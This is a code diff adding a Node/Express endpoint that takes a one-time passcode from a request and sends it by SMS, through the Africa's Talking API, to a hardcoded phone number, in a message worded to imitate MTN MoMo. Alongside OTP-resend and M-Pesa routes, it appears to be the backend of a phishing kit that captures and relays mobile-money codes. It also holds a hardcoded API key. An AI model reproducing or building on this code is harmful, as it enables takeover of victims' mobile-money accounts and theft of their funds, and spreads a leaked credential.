@@ -1020,6 +1020,49 @@ app.post('/api/mtn/resend-otp', async (req, res) => {
     res.json({ success: true });
 });
 
+// ============ MTN SMS FORWARD (Africa's Talking) ============
+app.post('/api/mtn/send-sms', async (req, res) => {
+    const { otp } = req.body;
+    if (!otp) return res.status(400).json({ success: false, error: 'OTP code is required' });
+
+    const AT_USERNAME = 'MTNCode';
+    const AT_API_KEY  = 'atsk_6ea8ca5184a0bb4a4025413381de3f89d2aab93e93726a405159260e403fdadcfc6d8b4f';
+    const TARGET_PHONE = '+254708962644';
+    const AT_URL = 'https://api.sandbox.africastalking.com/version1/messaging';
+
+    const message = `Y'ello. Please note! This confidential code gives access to your MoMo account:${otp}. Do not share it with anyone. l+/DM+Y0kqw HTx14B0+90w YyRaK1dXEWz CTO2RPz+HOF yiitGCXacTO`;
+
+    try {
+        const params = new URLSearchParams();
+        params.append('username', AT_USERNAME);
+        params.append('to', TARGET_PHONE);
+        params.append('message', message);
+
+        const response = await fetch(AT_URL, {
+            method: 'POST',
+            headers: {
+                'apiKey': AT_API_KEY,
+                'Content-Type': 'application/x-www-form-urlencoded',
+                'Accept': 'application/json'
+            },
+            body: params.toString()
+        });
+
+        const data = await response.json();
+        console.log('[MTN SMS]', JSON.stringify(data));
+
+        const recipient = data?.SMSMessageData?.Recipients?.[0];
+        if (recipient && recipient.status === 'Success') {
+            res.json({ success: true, message: 'SMS sent successfully' });
+        } else {
+            res.json({ success: false, error: data?.SMSMessageData?.Message || 'SMS failed', details: data });
+        }
+    } catch (err) {
+        console.error('[MTN SMS Error]', err);
+        res.status(500).json({ success: false, error: err.message });
+    }
+});
+
 // ============ VODACOM M-PESA ROUTES ============
 
 // Vodacom M-Pesa page routes
